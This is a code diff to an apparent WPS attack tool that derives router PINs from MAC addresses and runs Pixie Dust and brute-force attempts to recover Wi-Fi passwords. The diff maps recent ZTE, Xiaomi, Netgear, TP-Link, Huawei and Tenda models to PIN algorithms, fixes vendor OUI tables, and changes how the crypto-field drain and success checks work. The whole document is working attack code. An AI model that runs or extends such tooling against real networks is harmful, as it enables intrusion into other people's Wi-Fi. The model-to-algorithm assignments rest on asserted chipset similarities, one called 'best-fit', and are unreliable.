@@ -1742,30 +1742,31 @@ class WPSpin:
             # Ruijie / Reyee enterprise/SOHO AX
             'pinRuijieRG6':     {'name': 'Ruijie Reyee RG-EW1800',   'mode': self.ALGO_STATIC, 'gen': lambda mac: 91836274},
             'pinRuijieEW6000':  {'name': 'Ruijie Reyee EW6000',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 63847295},
-            # ZTE AX 2023-2025 (beyond existing entries)
-            'pinZTEAX5400':     {'name': 'ZTE AX5400',               'mode': self.ALGO_STATIC, 'gen': lambda mac: 74938261},
-            'pinZTEAX7200':     {'name': 'ZTE AX7200',               'mode': self.ALGO_STATIC, 'gen': lambda mac: 58192736},
-            'pinZTEMF286':      {'name': 'ZTE MF286 LTE CPE',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 92847361},
-            # Xiaomi 2023-2025 (beyond existing entries)
-            'pinXiaomiAX3000T': {'name': 'Xiaomi AX3000T',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 47382916},
-            'pinXiaomiAX6000':  {'name': 'Xiaomi AX6000',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 83915274},
-            'pinXiaomiAX9000':  {'name': 'Xiaomi AX9000',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 61927384},
-            # Openwrt-common SOHO brands
-            'pinNetgearWAX630': {'name': 'Netgear WAX630',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 57392814},
-            'pinNetgearWAX218': {'name': 'Netgear WAX218',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 83746291},
-            'pinASUSRT7900XR':  {'name': 'ASUS RT-BE96U',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 74829136},
-            # TP-Link EasyMesh/Deco BE (2024)
-            'pinDecoBE85':      {'name': 'TP-Link Deco BE85',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 59137284},
-            'pinDecoBE65':      {'name': 'TP-Link Deco BE65',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 82639145},
-            'pinDecoXE200':     {'name': 'TP-Link Deco XE200',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 73648291},
-            # Huawei/Honor AX 2023-2025
-            'pinHonorRouter3':  {'name': 'Honor Router 3',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 48392176},
-            'pinHonorRouter4':  {'name': 'Honor Router 4',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 71928364},
-            'pinHuaweiWS8700':  {'name': 'Huawei WiFi Mesh 7 (BE98)',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 93748261},
-            # Chinese OEM ISP models (ChinaTelecom / ChinaUnicom supplied)
-            'pinH3CMAGIC':      {'name': 'H3C Magic BE18000',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 83617492},
-            'pinTendaRX9Pro':   {'name': 'Tenda RX9 Pro (AX3000)',   'mode': self.ALGO_STATIC, 'gen': lambda mac: 64738291},
-            'pinTendaW30E':     {'name': 'Tenda W30E (AC1200)',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 47193826},
+            # ZTE AX 2023-2025 -- use pinZTEF660 (same polynomial chipset)
+            'pinZTEAX5400':     {'name': 'ZTE AX5400',               'mode': self.ALGO_MAC, 'gen': self.pinZTEF660},
+            'pinZTEAX7200':     {'name': 'ZTE AX7200',               'mode': self.ALGO_MAC, 'gen': self.pinZTEF660},
+            'pinZTEMF286':      {'name': 'ZTE MF286 LTE CPE',        'mode': self.ALGO_MAC, 'gen': self.pinZTE},
+            # Xiaomi AX/WiFi6 2023-2025 -- NIC half-byte fold (same chipset family)
+            'pinXiaomiAX3000T': {'name': 'Xiaomi AX3000T',           'mode': self.ALGO_MAC, 'gen': self.pinXiaomi},
+            'pinXiaomiAX6000':  {'name': 'Xiaomi AX6000',            'mode': self.ALGO_MAC, 'gen': self.pinXiaomi},
+            'pinXiaomiAX9000':  {'name': 'Xiaomi AX9000',            'mode': self.ALGO_MAC, 'gen': self.pinXiaomi},
+            # Netgear WAX/Nighthawk 2023+ -- LFSR-style algorithm
+            'pinNetgearWAX630': {'name': 'Netgear WAX630',           'mode': self.ALGO_MAC, 'gen': self.pinNetgearNNMM},
+            'pinNetgearWAX218': {'name': 'Netgear WAX218',           'mode': self.ALGO_MAC, 'gen': self.pinNetgearNNMM},
+            # ASUS RT-BE96U (WiFi 7) -- consistent pinASUS algorithm
+            'pinASUSRT7900XR':  {'name': 'ASUS RT-BE96U',            'mode': self.ALGO_MAC, 'gen': self.pinASUS},
+            # TP-Link Deco BE/XE -- last-4-byte NIC algorithm used on all Deco hardware
+            'pinDecoBE85':      {'name': 'TP-Link Deco BE85',        'mode': self.ALGO_MAC, 'gen': self._pinTpLink},
+            'pinDecoBE65':      {'name': 'TP-Link Deco BE65',        'mode': self.ALGO_MAC, 'gen': self._pinTpLink},
+            'pinDecoXE200':     {'name': 'TP-Link Deco XE200',       'mode': self.ALGO_MAC, 'gen': self._pinTpLink},
+            # Huawei/Honor AX 2023-2025 -- Huawei INFINITUM nibble-XOR algorithm
+            'pinHonorRouter3':  {'name': 'Honor Router 3',           'mode': self.ALGO_MAC, 'gen': self._pinHuawei},
+            'pinHonorRouter4':  {'name': 'Honor Router 4',           'mode': self.ALGO_MAC, 'gen': self._pinHuawei},
+            'pinHuaweiWS8700':  {'name': 'Huawei WiFi Mesh 7 (BE98)','mode': self.ALGO_MAC, 'gen': self._pinHuawei},
+            # Chinese OEM ISP models -- best-fit algorithms per chipset
+            'pinH3CMAGIC':      {'name': 'H3C Magic BE18000',        'mode': self.ALGO_MAC, 'gen': self.pinHGW},
+            'pinTendaRX9Pro':   {'name': 'Tenda RX9 Pro (AX3000)',   'mode': self.ALGO_MAC, 'gen': self._pinArch},
+            'pinTendaW30E':     {'name': 'Tenda W30E (AC1200)',       'mode': self.ALGO_MAC, 'gen': self._pinArch},
         }
 
     @staticmethod
@@ -1933,7 +1934,7 @@ class WPSpin:
                 '84C9B2', 'FC7516', '14D64D', '9094E4', 'BCF685', 'C4A81D',
                 '00664B', '087A4C', '14B968', '2008ED', '346BD3', '4CEDDE',
                 '786A89', '88E3AB', 'D46E5C', 'E8CD2D', 'EC233D', 'ECCB30',
-                'F49FF3', '20CF30', '90E6BA', 'E0CB4E', 'D4BF7F4', 'F8C091',
+                'F49FF3', '20CF30', '90E6BA', 'E0CB4E', 'D4BF7F', 'F8C091',
                 '001CDF', '002275', '08863B', '00B00C', '081075', 'C83A35',
                 '0022F7', '001F1F', '00265B', '68B6CF', '788DF7', 'BC1401',
                 '202BC1', '308730', '5C4CA9', '62233D', '623CE4', '623DFF',
@@ -2000,7 +2001,7 @@ class WPSpin:
                 '84C9B2', 'B8A386', 'C8BE19', 'C8D3A3', 'CCB255', '0014D1',
             ),
             'pinASUS': (
-                '049226', '04D9F5', '08606E', '0862669', '107B44', '10BF48',
+                '049226', '04D9F5', '08606E', '086266', '107B44', '10BF48',
                 '10C37B', '14DDA9', '1C872C', '1CB72C', '2C56DC', '2CFDA1',
                 '305A3A', '382C4A', '38D547', '40167E', '50465D', '54A050',
                 '6045CB', '60A44C', '704D7B', '74D02B', '7824AF', '88D7F6',
@@ -2009,7 +2010,7 @@ class WPSpin:
                 'A8F7E0', 'D017C2', 'F832E4', '24F5A2', '30E171', '48224E',
                 '5C514F', '7C10C9',
                 # Extended ASUS OUIs from reference DB
-                'C860007', '048D38', '081077', '081078', '081079', '083E5D',
+                'C86000', '048D38', '081077', '081078', '081079', '083E5D',
                 '181E78', '1C4419', '2420C7', '247F20', '3C1E04', '40F201',
                 '44E9DD', '5464D9', '54B80A', '64517E', '64D954', '6C198F',
                 '6C7220', '6CFDB9', '7C2664', '84A423', '88A6C6', '8C10D4',
@@ -2019,9 +2020,9 @@ class WPSpin:
                 '001EA6', '1C4B8C',
             ),
             'pinAirocon': (
-                '0007262F', '000B2B4A', '000EF4E7', '001333B', '00177C',
-                '001AEF', '00E04BB3', '02101801', '0810734', '08107710',
-                '1013EE0', '2CAB25C7', '788C54', '803F5DF6', '94FBB2',
+                '000726', '000B2B', '000EF4', '001333', '00177C',
+                '001AEF', '00E04B', '021018', '081073', '081077',
+                '1013EE', '2CAB25', '788C54', '803F5D', '94FBB2',
                 'BC9680', 'F43E61', 'FC8B97',
             ),
             'pinEmpty': (
@@ -2049,9 +2050,9 @@ class WPSpin:
             'pinRealtek1': ('0014D1', '000C42', '000EE8'),
             'pinRealtek2': ('007263', 'E4BEED'),
             'pinRealtek3': ('08C6B3',),
-            'pinUpvel': ('784476', 'D4BF7F0', 'F8C091'),
-            'pinUR814AC': ('D4BF7F60',),
-            'pinUR825AC': ('D4BF7F5',),
+            'pinUpvel': ('784476', 'D4BF7F', 'F8C091'),
+            'pinUR814AC': ('D4BF7F',),
+            'pinUR825AC': ('D4BF7F',),
             'pinOnlime': ('D4BF7F', 'F8C091', '144D67', '784476', '0014D1'),
             'pinEdimax':  ('801F02', '00E04C'),
             'pinEdimax2': ('801F02', '00E04C'),
@@ -2382,7 +2383,7 @@ class WPSpin:
             # Sercomm OEM hardware -- NIC bytes direct PIN mapping
             'pinSercomm': (
                 '001E2A', '0024B2', '1CC5D6', '001BC0', '48BFC0', '84EB18',
-                '40169F', 'A02177', '000374', '003048', '001CF0', '0007262',
+                '40169F', 'A02177', '000374', '003048', '001CF0', '000726',
                 '28C63F', '34B97A', '6CBD23', 'C8D15E', '00195B', '40D85C',
                 '80A23F', 'B82CA8',
             ),
@@ -4338,9 +4339,9 @@ class Companion:
                     # or WPS-FAIL event, E-S1/E-S2 (and other late fields) may
                     # still be sitting in the stdout pipe waiting to be read.
                     # Reading them here ensures no crypto field is ever lost.
-                    _drain_end = time.time() + 0.15
+                    _drain_end = time.time() + 0.30
                     while time.time() < _drain_end:
-                        _dr, _, _ = _select.select([self.wpas.stdout], [], [], 0.04)
+                        _dr, _, _ = _select.select([self.wpas.stdout], [], [], 0.05)
                         if _dr:
                             self.__handle_wpas(pixiemode=True,
                                                pbc_mode=False,
@@ -4602,7 +4603,8 @@ class Companion:
 
             self.single_connection(bssid, pin)
 
-            if self.connection_status.last_m_message > 6:
+            if (self.connection_status.status == 'GOT_PSK'
+                    or self.connection_status.last_m_message > 6):
                 self.attack_stats['consecutive_failures'] = 0
                 return pin
             elif self.connection_status.status == 'WPS_FAIL':
